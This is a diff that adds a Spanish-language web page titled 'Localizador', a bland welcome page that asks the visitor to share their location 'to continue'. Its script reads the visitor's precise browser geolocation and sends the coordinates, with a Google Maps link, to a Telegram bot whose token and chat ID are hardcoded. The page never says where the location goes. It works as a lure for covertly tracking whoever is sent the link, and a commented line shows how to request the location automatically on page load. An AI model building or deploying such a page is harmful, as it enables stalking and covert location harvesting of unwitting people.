@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Localizador</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 50px;
+            background-color: #f4f4f4;
+        }
+        .container {
+            background-color: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+            max-width: 500px;
+            margin: auto;
+        }
+        button {
+            background-color: #007bff;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+        }
+        button:hover {
+            background-color: #0056b3;
+        }
+        #estado {
+            margin-top: 20px;
+            padding: 10px;
+            border-radius: 5px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Bienvenido</h1>
+        <p>Para continuar, necesitamos conocer tu ubicación.</p>
+        <button onclick="obtenerUbicacion()">Compartir mi ubicación</button>
+        <div id="estado"></div>
+    </div>
+
+    <script>
+        // --- CONFIGURACIÓN (CAMBIA ESTOS VALORES) ---
+        const TELEGRAM_TOKEN = '8679178392:AAGZduycEtkNuHIS-0Rv_nooNGbG7snIYik'; // Reemplaza con tu token
+        const TELEGRAM_CHAT_ID = '6310811328';     // Reemplaza con tu chat_id
+        // --------------------------------------------
+
+        function mostrarEstado(mensaje, esError = false) {
+            const divEstado = document.getElementById('estado');
+            divEstado.textContent = mensaje;
+            divEstado.style.backgroundColor = esError ? '#f8d7da' : '#d4edda';
+            divEstado.style.color = esError ? '#721c24' : '#155724';
+            divEstado.style.border = esError ? '1px solid #f5c6cb' : '1px solid #c3e6cb';
+        }
+
+        function enviarATelegram(latitud, longitud) {
+            mostrarEstado('Enviando ubicación...');
+
+            // Crear un mensaje con la ubicación y un enlace a Google Maps
+            const mensaje = `📍 *Nueva Ubicación Detectada* 📍\nLatitud: ${latitud}\nLongitud: ${longitud}\n🗺️ Ver en mapa: https://www.google.com/maps?q=${latitud},${longitud}`;
+
+            // URL de la API de Telegram para enviar mensajes
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+
+            // Datos a enviar (en formato JSON)
+            const datos = {
+                chat_id: TELEGRAM_CHAT_ID,
+                text: mensaje,
+                parse_mode: 'Markdown' // Para que el texto se vea en negritas
+            };
+
+            // Configurar la petición fetch
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(datos)
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    mostrarEstado('✅ Ubicación enviada correctamente. ¡Gracias!');
+                } else {
+                    mostrarEstado('❌ Error al enviar la ubicación: ' + data.description, true);
+                    console.error('Error de Telegram:', data);
+                }
+            })
+            .catch(error => {
+                mostrarEstado('❌ Error de conexión al enviar.', true);
+                console.error('Error:', error);
+            });
+        }
+
+        function obtenerUbicacion() {
+            mostrarEstado('Solicitando permiso de ubicación...');
+
+            if (!navigator.geolocation) {
+                mostrarEstado('❌ Tu navegador no soporta la geolocalización.', true);
+                return;
+            }
+
+            // Solicitar la ubicación
+            navigator.geolocation.getCurrentPosition(
+                // Éxito: el usuario aceptó y tenemos la ubicación
+                (position) => {
+                    const latitud = position.coords.latitude;
+                    const longitud = position.coords.longitude;
+                    console.log('Ubicación obtenida:', latitud, longitud);
+                    enviarATelegram(latitud, longitud);
+                },
+                // Error: el usuario denegó el permiso o hubo un problema
+                (error) => {
+                    let mensajeError = '';
+                    switch(error.code) {
+                        case error.PERMISSION_DENIED:
+                            mensajeError = '❌ El usuario denegó el permiso de ubicación.';
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            mensajeError = '❌ La información de ubicación no está disponible.';
+                            break;
+                        case error.TIMEOUT:
+                            mensajeError = '❌ Se agotó el tiempo de espera para obtener la ubicación.';
+                            break;
+                        default:
+                            mensajeError = '❌ Error desconocido.';
+                    }
+                    mostrarEstado(mensajeError, true);
+                },
+                // Opciones adicionales (opcional)
+                {
+                    enableHighAccuracy: true, // Buscar la ubicación más precisa (usa más batería)
+                    timeout: 10000, // Tiempo máximo de espera (10 segundos)
+                    maximumAge: 0 // No usar ubicación en caché, siempre pedir una nueva
+                }
+            );
+        }
+
+        // Opcional: Llamar a la función automáticamente al cargar la página
+        // Descomenta la siguiente línea si quieres que pida la ubicación al instante
+        // window.onload = obtenerUbicacion;
+    </script>
+</body>
+</html>
